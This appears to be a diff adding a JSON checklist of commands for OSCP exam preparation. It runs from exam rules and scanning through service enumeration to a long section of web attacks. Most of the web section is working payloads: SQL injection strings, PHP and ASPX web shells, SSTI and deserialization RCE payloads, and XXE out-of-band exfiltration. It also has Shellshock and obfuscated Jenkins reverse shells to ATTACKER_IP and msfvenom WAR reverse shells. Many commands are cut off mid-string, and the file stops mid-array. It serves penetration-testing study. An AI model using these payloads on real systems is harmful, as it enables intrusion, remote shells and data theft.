@@ -1,0 +1,2546 @@
+[
+ {
+  "id": "v3-exam-0",
+  "phase": "Exam Rules & Strategy",
+  "title": "OSCP Exam Scoring",
+  "cmds": [
+   "Standalone: 10 pts initial access + 10 pts privesc = 20 pts each",
+   "AD set: Machine 1 = 10 pts, Machine 2 = 10 pts, DC = 20 pts",
+   "Common pass: full AD (40) + 2 full standalones (40) = 80 pts"
+  ]
+ },
+ {
+  "id": "v3-exam-1",
+  "phase": "Exam Rules & Strategy",
+  "title": "Tool Restrictions — READ THIS",
+  "cmds": [
+   "Allowed: nmap (all features), Nikto, Burp Suite, gobuster, feroxbuster, wpscan, hydra, hashcat, john, impacket",
+   "BANNED: sqlmap, sqlninja, db_autopwn, browser_autopwn, AutoSploit, any commercial auto-exploit tool",
+   "RESTRICTED: msfconsole, meterpreter, msfvenom payloads caught by multi/handler — ALL count as Metasploit use o"
+  ]
+ },
+ {
+  "id": "v3-exam-2",
+  "phase": "Exam Rules & Strategy",
+  "title": "Time Management",
+  "cmds": [
+   "Hours 0-1: Full port scan ALL machines, note services",
+   "Hours 1-6: AD set (use provided creds, chain through)",
+   "Hours 6-14: Standalones (3h each, rotate if stuck)",
+   "Hours 14+: Revisit stuck machines, verify ALL proofs"
+  ]
+ },
+ {
+  "id": "v3-exam-3",
+  "phase": "Exam Rules & Strategy",
+  "title": "Proof & Screenshot Requirements",
+  "cmds": [
+   "cat /root/proof.txt && whoami && hostname && ip addr",
+   "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig"
+  ]
+ },
+ {
+  "id": "v3-exam-4",
+  "phase": "Exam Rules & Strategy",
+  "title": "VPN & Workspace Setup",
+  "cmds": [
+   "sudo openvpn exam.ovpn",
+   "ip addr show tun0",
+   "mkdir -p oscp-exam/{standalone{1,2,3},ad-set}/{scans,exploits,loot,screenshots}",
+   "script -a oscp-exam/terminal-$(date +%H%M).log"
+  ]
+ },
+ {
+  "id": "v3-recon-1",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "Confirm you can reach the assigned targets",
+  "cmds": [
+   "ip -4 -o addr show tun0 || echo \"tun0 has no IPv4 address — the VPN is not connected\"",
+   "for ip in $ALL_IPS; do ip route get \"$ip\" >/dev/null 2>&1 && echo \"$ip routable\" || echo \"$ip NO ROUTE\"; done",
+   "for ip in $ALL_IPS; do ping -c1 -W2 \"$ip\" >/dev/null 2>&1 && echo \"$ip answers ping\" || echo \"$ip silent (ICMP"
+  ]
+ },
+ {
+  "id": "v3-sa-0",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "Full TCP port scan",
+  "cmds": [
+   "mkdir -p scans && sudo nmap -Pn --reason -p- --min-rate 1000 -oA scans/alltcp $ALL_IPS",
+   "mkdir -p scans && sudo nmap -Pn -p- --min-rate 1000 -oA scans/alltcp $IP >/dev/null; ports=$(grep -E '^[0-9]+/"
+  ]
+ },
+ {
+  "id": "v3-sa-1",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "Targeted service and version detection",
+  "cmds": [
+   "mkdir -p scans && nmap -Pn --reason -sCV -p <PORTS> -oA scans/targeted $ALL_IPS"
+  ]
+ },
+ {
+  "id": "v4-recon-udp",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "UDP scanning",
+  "cmds": [
+   "sudo nmap -Pn --reason -sU --top-ports 50 -oA scans/udp-top50 $IP"
+  ]
+ },
+ {
+  "id": "v3-sa-2",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "Identify the operating system",
+  "cmds": [
+   "ping -c 1 $IP | grep ttl"
+  ]
+ },
+ {
+  "id": "v3-sa-2b",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "Resolve hostnames and virtual hosts",
+  "cmds": [
+   "echo '$IP  $HOSTNAME $HOSTNAME.domain.local domain.local' | sudo tee -a /etc/hosts",
+   "grep -E \"(^|[[:space:]])$IP([[:space:]]|$)\" /etc/hosts; getent hosts $HOSTNAME || echo \"name does not resolve "
+  ]
+ },
+ {
+  "id": "v4-recon-services",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "Move to service-specific enumeration",
+  "cmds": [
+   "Tick each open port in the Services panel at the top of the checklist"
+  ]
+ },
+ {
+  "id": "v3-recon-searchmap",
+  "phase": "Standalone: Recon & Scanning",
+  "title": "Research and review the findings",
+  "cmds": [
+   "searchmap --xml scans/targeted.xml",
+   "searchsploit '<product>' '<version>'"
+  ]
+ },
+ {
+  "id": "v3-recon-0",
+  "phase": "Reference: Nmap NSE Scripts",
+  "title": "Nmap NSE script categories — when to use each",
+  "cmds": [
+   "nmap -Pn --reason --script='safe and discovery' -p <PORTS> $IP",
+   "ls /usr/share/nmap/scripts/ | grep smb"
+  ]
+ },
+ {
+  "id": "v3-enum-nxcplus",
+  "phase": "Standalone: Service Enumeration",
+  "title": "nxc_plus — run FIRST: multi-protocol auto-enum",
+  "cmds": [
+   "nxc_plus -t $IP",
+   "nxc_plus -t $IP -u user -p 'password'"
+  ]
+ },
+ {
+  "id": "v3-sa-3",
+  "phase": "Standalone: Service Enumeration",
+  "title": "HTTP/HTTPS enumeration (80, 443, 8080, etc.)",
+  "cmds": [
+   "whatweb http://$IP",
+   "mkdir -p scans && gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-director",
+   "curl -s http://$IP/robots.txt; curl -s http://$IP/sitemap.xml; curl -s http://$IP/.git/HEAD; curl -s http://$I"
+  ]
+ },
+ {
+  "id": "v3-sa-4",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SMB enumeration (139, 445)",
+  "cmds": [
+   "smbclient -N -L //$IP",
+   "smbmap -H $IP -u '' -p ''",
+   "enum4linux-ng $IP -A",
+   "nmap -Pn --reason --script smb-vuln* -p 445 $IP"
+  ]
+ },
+ {
+  "id": "v3-sa-5",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SSH enumeration (22)",
+  "cmds": [
+   "nmap -Pn --reason -sV -p 22 --script ssh-auth-methods,ssh2-enum-algos $IP"
+  ]
+ },
+ {
+  "id": "v3-sa-6",
+  "phase": "Standalone: Service Enumeration",
+  "title": "FTP enumeration (21)",
+  "cmds": [
+   "nmap -Pn --reason --script ftp-anon,ftp-bounce,ftp-vsftpd-backdoor,ftp-syst -p 21 $IP",
+   "ftp $IP",
+   "wget -m ftp://anonymous:@$IP"
+  ]
+ },
+ {
+  "id": "v3-sa-7",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SNMP enumeration (161 UDP)",
+  "cmds": [
+   "snmpwalk -v2c -c public $IP",
+   "snmp-check $IP -c public"
+  ]
+ },
+ {
+  "id": "v3-sa-8",
+  "phase": "Standalone: Service Enumeration",
+  "title": "NFS enumeration (2049)",
+  "cmds": [
+   "showmount -e $IP",
+   "mkdir /tmp/nfs && sudo mount -t nfs $IP:/sharename /tmp/nfs"
+  ]
+ },
+ {
+  "id": "v3-sa-9",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SMTP enumeration (25)",
+  "cmds": [
+   "nmap -Pn --reason --script smtp-enum-users,smtp-commands,smtp-open-relay -p 25 $IP",
+   "smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/Names/names.txt -t $IP"
+  ]
+ },
+ {
+  "id": "v3-sa-10",
+  "phase": "Standalone: Service Enumeration",
+  "title": "DNS enumeration (53)",
+  "cmds": [
+   "dig axfr @$IP domain.local",
+   "dig @$IP -x $IP"
+  ]
+ },
+ {
+  "id": "v3-sa-11",
+  "phase": "Standalone: Service Enumeration",
+  "title": "RPC / RID cycling (111, 135)",
+  "cmds": [
+   "rpcclient -U '' -N $IP -c 'enumdomusers'",
+   "nxc smb $IP -u '' -p '' --rid-brute"
+  ]
+ },
+ {
+  "id": "v3-sa-12",
+  "phase": "Standalone: Service Enumeration",
+  "title": "MySQL / MSSQL / database enumeration (3306, 1433)",
+  "cmds": [
+   "nmap -Pn --reason --script ms-sql-info,ms-sql-ntlm-info,ms-sql-empty-password -p 1433 $IP",
+   "nmap -Pn --reason --script mysql-enum,mysql-empty-password,mysql-vuln-cve2012-2122 -p 3306 $IP",
+   "nxc mssql $IP -u sa -p '' --local-auth"
+  ]
+ },
+ {
+  "id": "v3-sa-13",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Kerberos enumeration (88)",
+  "cmds": [
+   "kerbrute userenum -d domain.local --dc $IP /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt",
+   "impacket-GetNPUsers domain.local/ -dc-ip $IP -usersfile users.txt -no-pass"
+  ]
+ },
+ {
+  "id": "v3-sa-14",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Redis / Memcached / unusual services",
+  "cmds": [
+   "nc $IP '<PORT>'",
+   "searchsploit '<service-name>'",
+   "redis-cli -h $IP info"
+  ]
+ },
+ {
+  "id": "v3-sa-14a",
+  "phase": "Standalone: Service Enumeration",
+  "title": "LDAP enumeration (389, 636)",
+  "cmds": [
+   "ldapsearch -x -H ldap://$IP -b '' -s base namingContexts",
+   "ldapsearch -x -H ldap://$IP -b 'DC=domain,DC=local' '(objectClass=person)' sAMAccountName description memberOf"
+  ]
+ },
+ {
+  "id": "v3-sa-14b",
+  "phase": "Standalone: Service Enumeration",
+  "title": "RDP enumeration (3389)",
+  "cmds": [
+   "nmap -Pn --reason --script rdp-enum-encryption,rdp-ntlm-info -p 3389 $IP",
+   "xfreerdp /v:$IP /u:user /p:password /clipboard /cert-ignore /dynamic-resolution"
+  ]
+ },
+ {
+  "id": "v3-sa-14c",
+  "phase": "Standalone: Service Enumeration",
+  "title": "WinRM enumeration (5985, 5986)",
+  "cmds": [
+   "nmap -Pn --reason -sV -p 5985,5986 $IP",
+   "nxc winrm $IP -u 'user' -p 'password'",
+   "evil-winrm -i $IP -u 'user' -p 'password'"
+  ]
+ },
+ {
+  "id": "v3-sa-14d",
+  "phase": "Standalone: Service Enumeration",
+  "title": "VNC enumeration (5900+)",
+  "cmds": [
+   "nmap -Pn --reason --script vnc-info,vnc-brute -p 5900 $IP",
+   "vncviewer $IP::5900"
+  ]
+ },
+ {
+  "id": "v3-sa-14e",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Telnet & unusual ports (23, unknown)",
+  "cmds": [
+   "nmap -Pn --reason -sV -p 23 $IP",
+   "telnet $IP 23",
+   "nc $IP '<PORT>'"
+  ]
+ },
+ {
+  "id": "v3-sa-14f",
+  "phase": "Standalone: Service Enumeration",
+  "title": "POP3 / IMAP email enumeration (110, 143, 993, 995)",
+  "cmds": [
+   "nmap -Pn --reason --script pop3-capabilities,pop3-ntlm-info -p 110 $IP",
+   "nmap -Pn --reason --script imap-capabilities,imap-ntlm-info -p 143 $IP",
+   "telnet $IP 110"
+  ]
+ },
+ {
+  "id": "v3-sa-14g",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Tomcat manager (8080, 8443)",
+  "cmds": [
+   "curl -u 'tomcat:s3cret' http://$IP:8080/manager/html",
+   "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o shell.war",
+   "curl -u 'tomcat:s3cret' --upload-file shell.war 'http://$IP:8080/manager/text/deploy?path=/shell'",
+   "curl http://$IP:8080/shell/"
+  ]
+ },
+ {
+  "id": "v3-sa-14h",
+  "phase": "Standalone: Service Enumeration",
+  "title": "WordPress deep enumeration",
+  "cmds": [
+   "wpscan --url http://$IP --enumerate ap,at,u,cb,dbe --plugins-detection aggressive --api-token '<TOKEN>'",
+   "curl -s http://$IP/wp-json/wp/v2/users | jq '.[].slug'",
+   "curl -s http://$IP/wp-content/debug.log 2>/dev/null | head -50"
+  ]
+ },
+ {
+  "id": "v3-sa-web0",
+  "phase": "Standalone: Web Attacks",
+  "title": "Web first move — fingerprint → dirbust → vhost (do this FIRST)",
+  "cmds": [
+   "whatweb http://$IP && curl -sI http://$IP",
+   "curl -s http://$IP/robots.txt; curl -s http://$IP/ | grep -iE 'href|action|src=|<!--|input'",
+   "feroxbuster -u http://$IP -x php,html,txt,bak,zip -r",
+   "ffuf -u http://$IP/ -H 'Host: FUZZ.<DOMAIN>' -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000."
+  ]
+ },
+ {
+  "id": "v3-sa-15",
+  "phase": "Standalone: Web Attacks",
+  "title": "Manual SQL injection (SQLmap is BANNED)",
+  "cmds": [
+   "' OR 1=1-- -",
+   "' AND 1=1-- -",
+   "' UNION SELECT 1,2,3-- -",
+   "' UNION SELECT null,username,password FROM users-- -"
+  ]
+ },
+ {
+  "id": "v3-sa-16",
+  "phase": "Standalone: Web Attacks",
+  "title": "Local File Inclusion (LFI) & log poisoning",
+  "cmds": [
+   "curl http://$IP/page.php?file=../../../etc/passwd",
+   "curl http://$IP/page.php?file=php://filter/convert.base64-encode/resource=index.php",
+   "curl -A '<?php system($_GET[\"cmd\"]); ?>' http://$IP/",
+   "curl 'http://$IP/page.php?file=/var/log/apache2/access.log&cmd=whoami'"
+  ]
+ },
+ {
+  "id": "v3-sa-17",
+  "phase": "Standalone: Web Attacks",
+  "title": "Remote File Inclusion (RFI)",
+  "cmds": [
+   "echo '<?php system($_GET[\"cmd\"]); ?>' > shell.php && python3 -m http.server 80",
+   "curl 'http://$IP/page.php?file=http://ATTACKER_IP/shell.php&cmd=whoami'"
+  ]
+ },
+ {
+  "id": "v3-sa-18",
+  "phase": "Standalone: Web Attacks",
+  "title": "Command injection",
+  "cmds": [
+   "; whoami",
+   "| whoami",
+   "$(whoami)",
+   "curl http://ATTACKER_IP/$(whoami)"
+  ]
+ },
+ {
+  "id": "v3-sa-19",
+  "phase": "Standalone: Web Attacks",
+  "title": "File upload attacks",
+  "cmds": [
+   "echo '<?php system($_GET[\"cmd\"]); ?>' > shell.php",
+   "cp shell.php shell.php.jpg",
+   "curl http://$IP/uploads/shell.php?cmd=whoami"
+  ]
+ },
+ {
+  "id": "v3-sa-20",
+  "phase": "Standalone: Web Attacks",
+  "title": "CMS exploitation (WordPress, Drupal, Joomla)",
+  "cmds": [
+   "wpscan --url http://$IP --enumerate ap,at,u --api-token '<YOUR_TOKEN>'"
+  ]
+ },
+ {
+  "id": "v3-sa-21",
+  "phase": "Standalone: Web Attacks",
+  "title": "Server-Side Template Injection (SSTI)",
+  "cmds": [
+   "{{7*7}}",
+   "{{config}}",
+   "{{request.application.__globals__.__builtins__.__import__('os').popen('whoami').read()}}"
+  ]
+ },
+ {
+  "id": "v3-sa-22",
+  "phase": "Standalone: Web Attacks",
+  "title": "XXE (XML External Entity) injection",
+  "cmds": [
+   "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
+   "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://ATTACKER_IP/xxe\">]><foo>&xxe;</foo>"
+  ]
+ },
+ {
+  "id": "v3-sa-23",
+  "phase": "Standalone: Web Attacks",
+  "title": "Insecure deserialization",
+  "cmds": [
+   "java -jar ysoserial.jar CommonsCollections1 'whoami' | base64 -w0"
+  ]
+ },
+ {
+  "id": "v3-sa-24",
+  "phase": "Standalone: Web Attacks",
+  "title": "Default credentials & brute force login",
+  "cmds": [
+   "curl -u 'admin:admin' http://$IP/admin/",
+   "curl -u 'tomcat:s3cret' http://$IP:8080/manager/html",
+   "hydra -l admin -P /usr/share/seclists/Passwords/Default-Credentials/default-passwords.txt $IP http-post-form '"
+  ]
+ },
+ {
+  "id": "v3-sa-24a",
+  "phase": "Standalone: Web Attacks",
+  "title": "SSRF (Server-Side Request Forgery)",
+  "cmds": [
+   "curl 'http://$IP/fetch?url=http://ATTACKER_IP/'",
+   "curl 'http://$IP/fetch?url=http://127.0.0.1:8080/'",
+   "curl 'http://$IP/fetch?url=file:///etc/passwd'"
+  ]
+ },
+ {
+  "id": "v3-sa-24b",
+  "phase": "Standalone: Web Attacks",
+  "title": "Directory traversal / path traversal",
+  "cmds": [
+   "curl http://$IP/download?file=../../../etc/passwd",
+   "curl http://$IP/download?file=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+   "curl http://$IP/download?file=..\\..\\..\\windows\\win.ini"
+  ]
+ },
+ {
+  "id": "v3-sa-24c",
+  "phase": "Standalone: Web Attacks",
+  "title": "API enumeration & testing",
+  "cmds": [
+   "curl http://$IP/swagger.json 2>/dev/null || curl http://$IP/api-docs 2>/dev/null || curl http://$IP/openapi.js",
+   "gobuster dir -u http://$IP/api -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt -t 50",
+   "curl -s http://$IP/api/v1/users | jq ."
+  ]
+ },
+ {
+  "id": "v3-sa-24d",
+  "phase": "Standalone: Web Attacks",
+  "title": "JWT token attacks",
+  "cmds": [
+   "echo '<JWT_TOKEN>' | cut -d. -f2 | base64 -d 2>/dev/null | jq .",
+   "python3 jwt_tool.py <JWT> -T",
+   "python3 jwt_tool.py <JWT> -C -d /usr/share/wordlists/rockyou.txt"
+  ]
+ },
+ {
+  "id": "v3-sa-24e",
+  "phase": "Standalone: Web Attacks",
+  "title": "Subdomain & vhost enumeration",
+  "cmds": [
+   "dig axfr @$IP domain.local",
+   "gobuster vhost -u http://$IP -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-dom"
+  ]
+ },
+ {
+  "id": "v3-web-0",
+  "phase": "Standalone: Web Attacks",
+  "title": "SQL injection — MySQL UNION extraction deep dive",
+  "cmds": [
+   "' ORDER BY 1-- -",
+   "' UNION SELECT NULL,NULL,NULL-- -",
+   "' UNION SELECT NULL,GROUP_CONCAT(table_name),NULL FROM information_schema.tables WHERE table_schema=database()",
+   "' UNION SELECT NULL,GROUP_CONCAT(username,0x3a,password SEPARATOR 0x0a),NULL FROM users-- -"
+  ]
+ },
+ {
+  "id": "v3-web-1",
+  "phase": "Standalone: Web Attacks",
+  "title": "SQL injection — MSSQL-specific techniques",
+  "cmds": [
+   "'; EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;--",
+   "'; EXEC xp_cmdshell 'whoami';-- -",
+   "'; EXEC xp_dirtree '\\\\ATTACKER_IP\\share';-- -"
+  ]
+ },
+ {
+  "id": "v3-web-2",
+  "phase": "Standalone: Web Attacks",
+  "title": "SQL injection — PostgreSQL techniques",
+  "cmds": [
+   "'; SELECT version();-- -",
+   "'; COPY (SELECT '') TO PROGRAM 'whoami';-- -",
+   "'; CREATE TABLE cmd_output(line TEXT); COPY cmd_output FROM PROGRAM 'id'; SELECT * FROM cmd_output;-- -"
+  ]
+ },
+ {
+  "id": "v3-web-3",
+  "phase": "Standalone: Web Attacks",
+  "title": "SQL injection — authentication bypass patterns",
+  "cmds": [
+   "' OR 1=1-- -",
+   "admin'-- -"
+  ]
+ },
+ {
+  "id": "v3-web-4",
+  "phase": "Standalone: Web Attacks",
+  "title": "SQL injection — blind boolean extraction",
+  "cmds": [
+   "' AND (SELECT LENGTH(database()))=5-- -",
+   "' AND SUBSTRING(database(),1,1)='a'-- -",
+   "' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>77-- -"
+  ]
+ },
+ {
+  "id": "v3-web-5",
+  "phase": "Standalone: Web Attacks",
+  "title": "SQL injection — NoSQL injection (MongoDB)",
+  "cmds": [
+   "{\"username\":{\"$ne\":\"\"},\"password\":{\"$ne\":\"\"}}",
+   "username[$ne]=x&password[$ne]=x",
+   "curl -X POST http://$IP/api/login -H 'Content-Type: application/json' -d '{\"username\":{\"$gt\":\"\"},\"password\":{\""
+  ]
+ },
+ {
+  "id": "v3-web-6",
+  "phase": "Standalone: Web Attacks",
+  "title": "LFI — Windows-specific paths to read",
+  "cmds": [
+   "curl http://$IP/page.php?file=..\\..\\..\\windows\\win.ini",
+   "curl http://$IP/page.php?file=..\\..\\..\\inetpub\\wwwroot\\web.config"
+  ]
+ },
+ {
+  "id": "v3-web-7",
+  "phase": "Standalone: Web Attacks",
+  "title": "LFI — Linux interesting files to read",
+  "cmds": [
+   "curl http://$IP/page.php?file=../../../etc/passwd",
+   "curl http://$IP/page.php?file=../../../var/www/html/config.php"
+  ]
+ },
+ {
+  "id": "v3-web-8",
+  "phase": "Standalone: Web Attacks",
+  "title": "LFI to RCE — PHP session poisoning",
+  "cmds": [
+   "curl -v http://$IP/ 2>&1 | grep -i 'set-cookie.*PHPSESSID'",
+   "curl -b 'PHPSESSID=test123' 'http://$IP/login.php' -d 'username=<?php system($_GET[\"cmd\"]); ?>&password=test'",
+   "curl 'http://$IP/page.php?file=../../../tmp/sess_test123&cmd=whoami'"
+  ]
+ },
+ {
+  "id": "v3-web-9",
+  "phase": "Standalone: Web Attacks",
+  "title": "LFI to RCE — email & /proc/self/fd poisoning",
+  "cmds": [
+   "swaks --to www-data@$IP --from attacker@evil.com --body '<?php system($_GET[\"cmd\"]); ?>' --server $IP",
+   "curl 'http://$IP/page.php?file=../../../var/mail/www-data&cmd=whoami'",
+   "curl 'http://$IP/page.php?file=../../../proc/self/fd/2&cmd=id'"
+  ]
+ },
+ {
+  "id": "v3-web-10",
+  "phase": "Standalone: Web Attacks",
+  "title": "File upload — bypass techniques deep dive",
+  "cmds": [
+   "printf 'GIF89a<?php system($_GET[\"cmd\"]); ?>' > shell.php.gif",
+   "curl -F 'file=@shell.php;type=image/jpeg' http://$IP/upload.php",
+   "cp shell.php shell.phtml && curl -F 'file=@shell.phtml' http://$IP/upload.php",
+   "for ext in php phtml php5 php7 phar inc; do echo \"Trying .$ext\"; curl -s -o /dev/null -w '%{http_code}' -F \"fi"
+  ]
+ },
+ {
+  "id": "v3-web-11",
+  "phase": "Standalone: Web Attacks",
+  "title": "File upload — IIS / Windows specific",
+  "cmds": [
+   "echo '<%@ Page Language=\"C#\" %><% System.Diagnostics.Process.Start(\"cmd.exe\", \"/c \" + Request[\"cmd\"]); %>' > s",
+   "curl -F 'file=@web.config' http://$IP/upload/",
+   "curl http://$IP/upload/shell.aspx?cmd=whoami"
+  ]
+ },
+ {
+  "id": "v3-web-12",
+  "phase": "Standalone: Web Attacks",
+  "title": "SSTI — Twig (PHP) exploitation",
+  "cmds": [
+   "{{7*7}}",
+   "{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}",
+   "{{['id']|filter('system')}}"
+  ]
+ },
+ {
+  "id": "v3-web-13",
+  "phase": "Standalone: Web Attacks",
+  "title": "SSTI — Freemarker & Velocity (Java)",
+  "cmds": [
+   "${7*7}",
+   "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+   "#set($cmd='id')#set($rt=$x.class.forName('java.lang.Runtime'))#set($exec=$rt.getRuntime().exec($cmd))$exec.wai"
+  ]
+ },
+ {
+  "id": "v3-web-14",
+  "phase": "Standalone: Web Attacks",
+  "title": "SSTI — detection & engine identification",
+  "cmds": [
+   "{{7*7}}",
+   "${7*7}",
+   "#{7*7}",
+   "{{7*'7'}}"
+  ]
+ },
+ {
+  "id": "v3-web-15",
+  "phase": "Standalone: Web Attacks",
+  "title": "XXE — blind out-of-band with external DTD",
+  "cmds": [
+   "cat > evil.dtd <<'DTD'\n<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYS",
+   "python3 -m http.server 80",
+   "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM \"http://ATTACKER_IP/evil.dtd\">%xxe;]><foo>test</foo>"
+  ]
+ },
+ {
+  "id": "v3-web-16",
+  "phase": "Standalone: Web Attacks",
+  "title": "Command injection — blind techniques",
+  "cmds": [
+   "; sleep 5",
+   "| ping -c 5 ATTACKER_IP",
+   "; curl http://ATTACKER_IP/$(whoami)",
+   "& ping -n 5 ATTACKER_IP &"
+  ]
+ },
+ {
+  "id": "v3-web-17",
+  "phase": "Standalone: Web Attacks",
+  "title": "Tomcat manager exploitation",
+  "cmds": [
+   "curl -u 'tomcat:s3cret' http://$IP:8080/manager/html",
+   "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o revshell.war",
+   "curl -u 'tomcat:s3cret' --upload-file revshell.war 'http://$IP:8080/manager/text/deploy?path=/shell'",
+   "curl http://$IP:8080/shell/"
+  ]
+ },
+ {
+  "id": "v3-web-18",
+  "phase": "Standalone: Web Attacks",
+  "title": "Jenkins exploitation",
+  "cmds": [
+   "curl -s http://$IP:8080/script",
+   "curl -d 'script=println+\"whoami\".execute().text' http://$IP:8080/script",
+   "curl -d 'script=def+cmd=\"bash+-c+{echo,YmFzaCAtaSA+JiAvZGV2L3RjcC9BVFRBQ0tFUl9JUC80NDMgMD4mMQ==}|{base64,-d}|{"
+  ]
+ },
+ {
+  "id": "v3-web-19",
+  "phase": "Standalone: Web Attacks",
+  "title": "phpMyAdmin exploitation",
+  "cmds": [
+   "curl -s http://$IP/phpmyadmin/ | grep -i 'phpmyadmin\\|version'",
+   "curl 'http://$IP/phpmyadmin/' -d 'pma_username=root&pma_password='",
+   "SELECT '<?php system($_GET[\"cmd\"]); ?>' INTO OUTFILE '/var/www/html/shell.php'"
+  ]
+ },
+ {
+  "id": "v3-web-20",
+  "phase": "Standalone: Web Attacks",
+  "title": "WebDAV exploitation",
+  "cmds": [
+   "davtest -url http://$IP/webdav/",
+   "curl -X PUT http://$IP/webdav/shell.php -d '<?php system($_GET[\"cmd\"]); ?>'",
+   "curl -X PUT http://$IP/webdav/shell.txt -d '<?php system($_GET[\"cmd\"]); ?>' && curl -X MOVE -H 'Destination: h"
+  ]
+ },
+ {
+  "id": "v3-web-21",
+  "phase": "Standalone: Web Attacks",
+  "title": "CGI-bin / Shellshock (CVE-2014-6271)",
+  "cmds": [
+   "gobuster dir -u http://$IP/cgi-bin/ -w /usr/share/seclists/Discovery/Web-Content/LEGACY-SERVICES/CGIs/CGIs.txt",
+   "curl -H 'User-Agent: () { :; }; echo; /usr/bin/id' http://$IP/cgi-bin/script.sh",
+   "curl -H 'User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' http://$IP/cgi-bin/script.sh"
+  ]
+ },
+ {
+  "id": "v3-web-22",
+  "phase": "Standalone: Web Attacks",
+  "title": "HTTP verb tampering & method override",
+  "cmds": [
+   "curl -X OPTIONS http://$IP/admin/ -v 2>&1 | grep 'Allow:'",
+   "curl -H 'X-HTTP-Method-Override: PUT' http://$IP/admin/",
+   "curl -H 'X-Original-URL: /admin/' http://$IP/"
+  ]
+ },
+ {
+  "id": "v3-web-23",
+  "phase": "Standalone: Web Attacks",
+  "title": "Cookie manipulation & session attacks",
+  "cmds": [
+   "echo 'base64cookievalue' | base64 -d",
+   "echo -n '{\"role\":\"admin\",\"user\":\"attacker\"}' | base64 -w0",
+   "flask-unsign --decode --cookie '<FLASK_SESSION_COOKIE>'"
+  ]
+ },
+ {
+  "id": "v3-web-24",
+  "phase": "Standalone: Web Attacks",
+  "title": "Password reset abuse",
+  "cmds": [
+   "nc -lvnp 80",
+   "curl -X POST http://$IP/reset -H 'Host: ATTACKER_IP' -d 'email=admin@target.com'",
+   "curl -X POST http://$IP/reset -H 'X-Forwarded-Host: ATTACKER_IP' -d 'email=victim@target.com'"
+  ]
+ },
+ {
+  "id": "v3-web-25",
+  "phase": "Standalone: Web Attacks",
+  "title": "IDOR (Insecure Direct Object Reference)",
+  "cmds": [
+   "curl -b 'session=YOUR_COOKIE' http://$IP/api/users/1",
+   "for i in $(seq 1 100); do curl -s -b 'session=YOUR_COOKIE' http://$IP/api/users/$i | jq -r '.username // empty",
+   "curl -X PUT -b 'session=YOUR_COOKIE' http://$IP/api/users/1 -d '{\"role\":\"admin\"}'"
+  ]
+ },
+ {
+  "id": "v3-web-26",
+  "phase": "Standalone: Web Attacks",
+  "title": "Open redirect exploitation",
+  "cmds": [
+   "curl -v 'http://$IP/redirect?url=http://ATTACKER_IP/' 2>&1 | grep -i 'location'",
+   "curl 'http://$IP/redirect?url=//ATTACKER_IP/'",
+   "curl 'http://$IP/redirect?url=http://127.0.0.1:8080/'"
+  ]
+ },
+ {
+  "id": "v3-web-27",
+  "phase": "Standalone: Web Attacks",
+  "title": "HTTP request smuggling basics",
+  "cmds": [
+   "printf 'POST / HTTP/1.1\\r\\nHost: $IP\\r\\nContent-Length: 6\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\nG' | n",
+   "printf 'POST / HTTP/1.1\\r\\nHost: $IP\\r\\nContent-Length: 3\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n1\\r\\nG\\r\\n0\\r\\n"
+  ]
+ },
+ {
+  "id": "v3-web-28",
+  "phase": "Standalone: Web Attacks",
+  "title": "WordPress — xmlrpc brute force",
+  "cmds": [
+   "curl -s -X POST http://$IP/xmlrpc.php -d '<?xml version=\"1.0\"?><methodCall><methodName>system.listMethods</met",
+   "curl -X POST http://$IP/xmlrpc.php -d '<?xml version=\"1.0\"?><methodCall><methodName>wp.getUsersBlogs</methodNa",
+   "wpscan --url http://$IP --passwords /usr/share/wordlists/rockyou.txt --usernames admin --max-threads 50"
+  ]
+ },
+ {
+  "id": "v3-web-29",
+  "phase": "Standalone: Web Attacks",
+  "title": "WordPress — admin to RCE",
+  "cmds": [
+   "curl -u 'admin:password' http://$IP/wp-admin/theme-editor.php?file=404.php&theme=twentytwentyone",
+   "system($_GET['cmd']);",
+   "curl 'http://$IP/wp-content/themes/twentytwentyone/404.php?cmd=whoami'"
+  ]
+ },
+ {
+  "id": "v3-web-30",
+  "phase": "Standalone: Web Attacks",
+  "title": "Drupal exploitation",
+  "cmds": [
+   "curl -s http://$IP/CHANGELOG.txt | head -5",
+   "droopescan scan drupal -u http://$IP -t 16",
